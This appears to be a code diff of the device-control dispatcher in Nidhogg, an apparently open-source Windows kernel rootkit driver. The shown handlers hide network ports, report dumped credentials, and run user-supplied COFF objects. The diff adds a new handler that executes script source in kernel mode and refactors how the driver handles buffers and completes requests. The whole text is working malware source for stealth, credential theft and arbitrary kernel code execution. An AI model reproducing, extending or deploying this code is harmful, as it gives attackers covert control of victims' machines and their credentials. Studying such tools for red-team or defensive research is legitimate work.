 			if (NT_SUCCESS(status))
 				NidhoggLogger.Info(DRIVER_PREFIX "Dumped credentials successfully.\n");
@@ -1157,7 +1289,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<IoctlHiddenPort*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<IoctlHiddenPort*>(buffer);
 
 		hiddenPort.Type = data->Type;
 		hiddenPort.Remote = data->Remote;
@@ -1195,9 +1327,9 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<IoctlHiddenPorts*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<IoctlHiddenPorts*>(buffer);
 
-		if (!NidhoggNetworkHandler->ListHiddenPorts(data)) {
+		if (!NidhoggNetworkHandler->ListHiddenPorts(data, outputMode)) {
 			NidhoggLogger.Error(DRIVER_PREFIX "Failed to list hidden ports.\n");
 			status = STATUS_UNSUCCESSFUL;
 			break;
@@ -1212,8 +1344,39 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<PortType*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<PortType*>(buffer);
 		NidhoggNetworkHandler->ClearHiddenPortsList(*data);
+		break;
+	}
+	case IOCTL_EXEC_SCRIPT:
+	{
+#ifdef NIDHOGG_SCRIPT_ENABLED
+		const ULONG requestHeader = FIELD_OFFSET(IoctlScriptRequest, Source);
+		const ULONG responseHeader = FIELD_OFFSET(IoctlScriptResponse, Text);
+		if (!buffer || inputSize < requestHeader ||
+			outputSize < responseHeader + 1) {
+			status = STATUS_INVALID_BUFFER_SIZE;
+			break;
+		}
+		auto request = static_cast<IoctlScriptRequest*>(buffer);
+		if (request->Version != SCRIPT_ABI_VERSION || request->SourceLength == 0 ||
+			request->SourceLength > SCRIPT_MAX_SOURCE_SIZE ||
+			request->SourceLength != inputSize - requestHeader) {
+			status = STATUS_INVALID_PARAMETER;
+			break;
+		}
+		if (KeGetCurrentIrql() != PASSIVE_LEVEL) {
+			status = STATUS_NOT_SUPPORTED;
+			break;
+		}
+		ULONG written = 0;
+		status = ExecuteScript(deviceObject, request->Source, request->SourceLength,
+			static_cast<IoctlScriptResponse*>(buffer),
+			outputSize, &written);
+		len = written;
+#else
+		status = STATUS_NOT_SUPPORTED;
+#endif
 		break;
 	}
 	case IOCTL_EXEC_NOF:
@@ -1227,7 +1390,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<IoctlCoff*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<IoctlCoff*>(buffer);
 		
 		if (!data->EntryName || 
 			data->DataSize == 0 ||
@@ -1297,15 +1460,13 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 		break;
 	}
 
-	// IrqlGuard will restore the original IRQL on exit, but ensuring that the IRQL is PASSIVE_LEVEL before calling to IoCompleteRequest.
+	// Restore the caller's IRQL when the shared dispatcher returns.
 	if (KeGetCurrentIrql() != PASSIVE_LEVEL) {
 		guard.SetExitIrql(guard.GetOriginalIrql());
 		guard.SetIrql(PASSIVE_LEVEL, true);
 	}
 
-	Irp->IoStatus.Status = status;
-	Irp->IoStatus.Information = len;
-	IoCompleteRequest(Irp, IO_NO_INCREMENT);
+	*information = len;
 	return status;
 }
 
